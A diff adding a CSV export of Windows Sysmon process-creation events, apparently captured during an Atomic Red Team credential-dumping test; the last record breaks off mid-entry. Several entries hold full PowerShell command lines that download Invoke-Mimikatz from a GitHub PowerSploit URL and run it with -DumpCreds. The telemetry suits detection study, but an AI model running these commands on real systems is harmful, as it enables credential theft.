@@ -1,0 +1,817 @@
+"Message","Id","Version","Qualifiers","Level","Task","Opcode","Keywords","RecordId","ProviderName","ProviderId","LogName","ProcessId","ThreadId","MachineName","UserId","TimeCreated","ActivityId","RelatedActivityId","ContainerLog","MatchedQueryIds","Bookmark","LevelDisplayName","OpcodeDisplayName","TaskDisplayName","KeywordsDisplayNames","Properties"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:51:33.289
+ProcessGuid: {cc616098-13b5-6b1a-1305-000000000300}
+ProcessId: 4344
+Image: C:\Windows\System32\taskhostw.exe
+FileVersion: 10.0.26100.7309 (WinBuild.160101.0800)
+Description: Host Process for Windows Tasks
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: taskhostw.exe
+CommandLine: taskhostw.exe
+CurrentDirectory: C:\WINDOWS\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {cc616098-f6f6-6b19-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=7ADEF9365BC735E5337C1BF651D13E8D,SHA256=B8BBDC0B05EE10DD81615C9BD890C5485CB1B6F731C7294C6A1114B473374653,IMPHASH=2196268E7A2880E3ADC74481297D0C4B
+ParentProcessGuid: {cc616098-f6f7-6b19-2400-000000000300}
+ParentProcessId: 1832
+ParentImage: C:\Windows\System32\svchost.exe
+ParentCommandLine: C:\WINDOWS\system32\svchost.exe -k netsvcs -p -s Schedule
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3898","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:51:33 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:51:19.225
+ProcessGuid: {cc616098-13a7-6b1a-1205-000000000300}
+ProcessId: 4888
+Image: C:\Windows\UUS\amd64\MoNotificationUx.exe
+FileVersion: 1451.2512.5042.0
+Description: Notifications host process
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: MoNotificationUx.exe
+CommandLine: C:\WINDOWS\uus\AMD64\MoNotificationUx.exe /ClearActiveNotifications /CV YbowYbja4EWBEyIz.1.0.0
+CurrentDirectory: C:\WINDOWS\system32\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=61F44B32B7E3353E3489DED6BE6DF7E9,SHA256=6FA2B555EC4B7D60E72A74A7FB34DEE2CF28ADCC5E92275C6562BEBEBBD335D0,IMPHASH=FBF565F1908D20082815A7EDDE3555F6
+ParentProcessGuid: {cc616098-1377-6b1a-df04-000000000300}
+ParentProcessId: 8976
+ParentImage: C:\Windows\UUS\amd64\MoUsoCoreWorker.exe
+ParentCommandLine: ""C:\WINDOWS\uus\AMD64\MoUsoCoreWorker.exe"" useprivatenamespaces
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3897","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:51:19 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:51:15.737
+ProcessGuid: {cc616098-13a3-6b1a-1005-000000000300}
+ProcessId: 9376
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+FileVersion: 10.0.26100.5074 (WinBuild.160101.0800)
+Description: Windows PowerShell
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: PowerShell.EXE
+CommandLine: ""powershell.exe"" & {Import-Module \""""C:\AtomicRedTeam\atomics\..\ExternalPayloads\Powersploit\Invoke-Mimikatz.ps1\"""" Invoke-Mimikatz -DumpCreds}
+CurrentDirectory: C:\Users\ADMINI~1\AppData\Local\Temp\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=A97E6573B97B44C96122BFA543A82EA1,SHA256=0FF6F2C94BC7E2833A5F7E16DE1622E5DBA70396F31C7D5F56381870317E8C46,IMPHASH=AFACF6DC9041114B198160AAB4D0AE77
+ParentProcessGuid: {cc616098-0f25-6b1a-a604-000000000300}
+ParentProcessId: 6308
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentUser: WIN-9UADL7S1REJ\Administrator","1","5",,"4","1","0","-9223372036854775808","3895","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:51:15 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:51:15.434
+ProcessGuid: {cc616098-13a3-6b1a-0f05-000000000300}
+ProcessId: 10760
+Image: C:\Windows\System32\whoami.exe
+FileVersion: 10.0.26100.1882 (WinBuild.160101.0800)
+Description: whoami - displays logged on user information
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: whoami.exe
+CommandLine: ""C:\WINDOWS\system32\whoami.exe""
+CurrentDirectory: C:\Users\Administrator\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=956692DADC5B2CEB46E9219F7A5BEFFA,SHA256=23240EF9F8B0A9A324110B1C2331DE31DC1B0E08F5359CB707E51A939AF56CD3,IMPHASH=E4464BCD92DF7AC69CCD074CB9C0EFED
+ParentProcessGuid: {cc616098-0f25-6b1a-a604-000000000300}
+ParentProcessId: 6308
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentUser: WIN-9UADL7S1REJ\Administrator","1","5",,"4","1","0","-9223372036854775808","3894","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:51:15 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:51:15.397
+ProcessGuid: {cc616098-13a3-6b1a-0e05-000000000300}
+ProcessId: 10432
+Image: C:\Windows\System32\HOSTNAME.EXE
+FileVersion: 10.0.26100.2161 (WinBuild.160101.0800)
+Description: Hostname APP
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: hostname.exe
+CommandLine: ""C:\WINDOWS\system32\HOSTNAME.EXE""
+CurrentDirectory: C:\Users\Administrator\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=0411E7CFE0D452AFE541C1EA45033168,SHA256=8FF283FB7A282A9B2B30235016669DFE795665BCBB254FD17AC31FA9308D89D9,IMPHASH=8CB84C534505B1E47EF25FA2CD9A16BB
+ParentProcessGuid: {cc616098-0f25-6b1a-a604-000000000300}
+ParentProcessId: 6308
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentUser: WIN-9UADL7S1REJ\Administrator","1","5",,"4","1","0","-9223372036854775808","3893","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:51:15 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:51:09.869
+ProcessGuid: {cc616098-139d-6b1a-0d05-000000000300}
+ProcessId: 11160
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+FileVersion: 10.0.26100.5074 (WinBuild.160101.0800)
+Description: Windows PowerShell
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: PowerShell.EXE
+CommandLine: ""C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe"" & {if (Test-Path \""""C:\AtomicRedTeam\atomics\..\ExternalPayloads\Powersploit\Invoke-Mimikatz.ps1\"""") { exit 0 } else { exit 1 }} 
+CurrentDirectory: C:\Users\ADMINI~1\AppData\Local\Temp\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=A97E6573B97B44C96122BFA543A82EA1,SHA256=0FF6F2C94BC7E2833A5F7E16DE1622E5DBA70396F31C7D5F56381870317E8C46,IMPHASH=AFACF6DC9041114B198160AAB4D0AE77
+ParentProcessGuid: {cc616098-0f25-6b1a-a604-000000000300}
+ParentProcessId: 6308
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentUser: WIN-9UADL7S1REJ\Administrator","1","5",,"4","1","0","-9223372036854775808","3890","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:51:09 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:51:05.518
+ProcessGuid: {cc616098-1399-6b1a-0b05-000000000300}
+ProcessId: 11088
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+FileVersion: 10.0.26100.5074 (WinBuild.160101.0800)
+Description: Windows PowerShell
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: PowerShell.EXE
+CommandLine: ""powershell.exe"" & {New-Item -Type Directory (Split-Path \""""C:\AtomicRedTeam\atomics\..\ExternalPayloads\Powersploit\Invoke-Mimikatz.ps1\"""") -ErrorAction Ignore -Force | Out-Null Invoke-WebRequest -Uri \""""https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f650520c4b1004daf8b3ec08007a0b945b91253a/Exfiltration/Invoke-Mimikatz.ps1\"""" -OutFile \""""C:\AtomicRedTeam\atomics\..\ExternalPayloads\Powersploit\Invoke-Mimikatz.ps1\"""" -UseBasicParsing}
+CurrentDirectory: C:\Users\ADMINI~1\AppData\Local\Temp\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=A97E6573B97B44C96122BFA543A82EA1,SHA256=0FF6F2C94BC7E2833A5F7E16DE1622E5DBA70396F31C7D5F56381870317E8C46,IMPHASH=AFACF6DC9041114B198160AAB4D0AE77
+ParentProcessGuid: {cc616098-0f25-6b1a-a604-000000000300}
+ParentProcessId: 6308
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentUser: WIN-9UADL7S1REJ\Administrator","1","5",,"4","1","0","-9223372036854775808","3885","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:51:05 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:51:04.442
+ProcessGuid: {cc616098-1398-6b1a-0a05-000000000300}
+ProcessId: 10980
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+FileVersion: 10.0.26100.5074 (WinBuild.160101.0800)
+Description: Windows PowerShell
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: PowerShell.EXE
+CommandLine: ""C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe"" & {if (Test-Path \""""C:\AtomicRedTeam\atomics\..\ExternalPayloads\Powersploit\Invoke-Mimikatz.ps1\"""") { exit 0 } else { exit 1 }} 
+CurrentDirectory: C:\Users\ADMINI~1\AppData\Local\Temp\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=A97E6573B97B44C96122BFA543A82EA1,SHA256=0FF6F2C94BC7E2833A5F7E16DE1622E5DBA70396F31C7D5F56381870317E8C46,IMPHASH=AFACF6DC9041114B198160AAB4D0AE77
+ParentProcessGuid: {cc616098-0f25-6b1a-a604-000000000300}
+ParentProcessId: 6308
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentUser: WIN-9UADL7S1REJ\Administrator","1","5",,"4","1","0","-9223372036854775808","3883","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:51:04 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:51:04.253
+ProcessGuid: {cc616098-1398-6b1a-0905-000000000300}
+ProcessId: 10840
+Image: C:\Windows\System32\whoami.exe
+FileVersion: 10.0.26100.1882 (WinBuild.160101.0800)
+Description: whoami - displays logged on user information
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: whoami.exe
+CommandLine: ""C:\WINDOWS\system32\whoami.exe""
+CurrentDirectory: C:\Users\Administrator\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=956692DADC5B2CEB46E9219F7A5BEFFA,SHA256=23240EF9F8B0A9A324110B1C2331DE31DC1B0E08F5359CB707E51A939AF56CD3,IMPHASH=E4464BCD92DF7AC69CCD074CB9C0EFED
+ParentProcessGuid: {cc616098-0f25-6b1a-a604-000000000300}
+ParentProcessId: 6308
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentUser: WIN-9UADL7S1REJ\Administrator","1","5",,"4","1","0","-9223372036854775808","3882","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:51:04 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:51:04.237
+ProcessGuid: {cc616098-1398-6b1a-0805-000000000300}
+ProcessId: 10828
+Image: C:\Windows\System32\HOSTNAME.EXE
+FileVersion: 10.0.26100.2161 (WinBuild.160101.0800)
+Description: Hostname APP
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: hostname.exe
+CommandLine: ""C:\WINDOWS\system32\HOSTNAME.EXE""
+CurrentDirectory: C:\Users\Administrator\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=0411E7CFE0D452AFE541C1EA45033168,SHA256=8FF283FB7A282A9B2B30235016669DFE795665BCBB254FD17AC31FA9308D89D9,IMPHASH=8CB84C534505B1E47EF25FA2CD9A16BB
+ParentProcessGuid: {cc616098-0f25-6b1a-a604-000000000300}
+ParentProcessId: 6308
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentUser: WIN-9UADL7S1REJ\Administrator","1","5",,"4","1","0","-9223372036854775808","3881","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:51:04 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:58.583
+ProcessGuid: {cc616098-1392-6b1a-0705-000000000300}
+ProcessId: 10824
+Image: C:\Windows\System32\directxdatabaseupdater.exe
+FileVersion: 10.0.26100.7309 (WinBuild.160101.0800)
+Description: DirectX Database Updater
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: DirectXDatabaseUpdater.exe
+CommandLine: C:\WINDOWS\system32\directxdatabaseupdater.exe -DatabaseComplete {5CE6E781-76BD-42AF-A791-67C54D5B7D61}
+CurrentDirectory: C:\WINDOWS\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {cc616098-f6f6-6b19-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=BD521B4F292E8C5BAD8BB96B145940C3,SHA256=311B1351AAF37ABE36FBD884A25CDEFF2FFEB6BB09FCE7411AE5619FA06AB93D,IMPHASH=74B611F908F64357720ABBF5DAF48BF3
+ParentProcessGuid: {cc616098-137a-6b1a-f304-000000000300}
+ParentProcessId: 9688
+ParentImage: C:\Windows\System32\svchost.exe
+ParentCommandLine: C:\WINDOWS\System32\svchost.exe -k netsvcs -p -s BITS
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3855","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:58 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:56.423
+ProcessGuid: {cc616098-1390-6b1a-0505-000000000300}
+ProcessId: 9560
+Image: C:\Windows\System32\sdbinst.exe
+FileVersion: 10.0.26100.32230 (WinBuild.160101.0800)
+Description: Application Compatibility Database Installer
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: sdbinst.exe
+CommandLine: C:\WINDOWS\System32\sdbinst.exe -m -bg
+CurrentDirectory: C:\WINDOWS\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {cc616098-f6f6-6b19-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=050C5D1647AF08377C8888729C3ABEBF,SHA256=CD826A65C0904E2FA78804EBA1232A625BD13584E9FD76419D5F0E2D4C34C0DA,IMPHASH=1B6EE3C1899EA90A8A3811555E1DA64E
+ParentProcessGuid: {cc616098-f770-6b19-8700-000000000300}
+ParentProcessId: 5580
+ParentImage: C:\Windows\System32\svchost.exe
+ParentCommandLine: C:\WINDOWS\system32\svchost.exe -k LocalSystemNetworkRestricted -p -s PcaSvc
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3838","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:56 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:50.075
+ProcessGuid: {cc616098-138a-6b1a-0205-000000000300}
+ProcessId: 8504
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+FileVersion: 10.0.26100.5074 (WinBuild.160101.0800)
+Description: Windows PowerShell
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: PowerShell.EXE
+CommandLine: ""powershell.exe"" & {if (Test-Path \""""C:\AtomicRedTeam\atomics\..\ExternalPayloads\Powersploit\Invoke-Mimikatz.ps1\"""") { exit 0 } else { exit 1 }}
+CurrentDirectory: C:\Users\ADMINI~1\AppData\Local\Temp\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=A97E6573B97B44C96122BFA543A82EA1,SHA256=0FF6F2C94BC7E2833A5F7E16DE1622E5DBA70396F31C7D5F56381870317E8C46,IMPHASH=AFACF6DC9041114B198160AAB4D0AE77
+ParentProcessGuid: {cc616098-0f25-6b1a-a604-000000000300}
+ParentProcessId: 6308
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentUser: WIN-9UADL7S1REJ\Administrator","1","5",,"4","1","0","-9223372036854775808","3821","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:50 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:49.763
+ProcessGuid: {cc616098-1389-6b1a-0105-000000000300}
+ProcessId: 11236
+Image: C:\Windows\System32\whoami.exe
+FileVersion: 10.0.26100.1882 (WinBuild.160101.0800)
+Description: whoami - displays logged on user information
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: whoami.exe
+CommandLine: ""C:\WINDOWS\system32\whoami.exe""
+CurrentDirectory: C:\Users\Administrator\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=956692DADC5B2CEB46E9219F7A5BEFFA,SHA256=23240EF9F8B0A9A324110B1C2331DE31DC1B0E08F5359CB707E51A939AF56CD3,IMPHASH=E4464BCD92DF7AC69CCD074CB9C0EFED
+ParentProcessGuid: {cc616098-0f25-6b1a-a604-000000000300}
+ParentProcessId: 6308
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentUser: WIN-9UADL7S1REJ\Administrator","1","5",,"4","1","0","-9223372036854775808","3820","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:49 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:49.748
+ProcessGuid: {cc616098-1389-6b1a-0005-000000000300}
+ProcessId: 11212
+Image: C:\Windows\System32\HOSTNAME.EXE
+FileVersion: 10.0.26100.2161 (WinBuild.160101.0800)
+Description: Hostname APP
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: hostname.exe
+CommandLine: ""C:\WINDOWS\system32\HOSTNAME.EXE""
+CurrentDirectory: C:\Users\Administrator\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=0411E7CFE0D452AFE541C1EA45033168,SHA256=8FF283FB7A282A9B2B30235016669DFE795665BCBB254FD17AC31FA9308D89D9,IMPHASH=8CB84C534505B1E47EF25FA2CD9A16BB
+ParentProcessGuid: {cc616098-0f25-6b1a-a604-000000000300}
+ParentProcessId: 6308
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentUser: WIN-9UADL7S1REJ\Administrator","1","5",,"4","1","0","-9223372036854775808","3819","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:49 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:45.567
+ProcessGuid: {cc616098-1385-6b1a-ff04-000000000300}
+ProcessId: 10804
+Image: C:\Windows\System32\UCConfigTask.exe
+FileVersion: -
+Description: -
+Product: -
+Company: -
+OriginalFileName: -
+CommandLine: ""C:\WINDOWS\system32\UCConfigTask.exe""
+CurrentDirectory: C:\WINDOWS\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {cc616098-f6f6-6b19-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=18D15434BB05E5F73F334CDEAE4776FD,SHA256=6F56D669FA425E718186A6FA133C6EE3D30550A634F639A7E19B0A364BE75E2E,IMPHASH=75AF2A195BD7CBDCEB4EDB2C9DB099B8
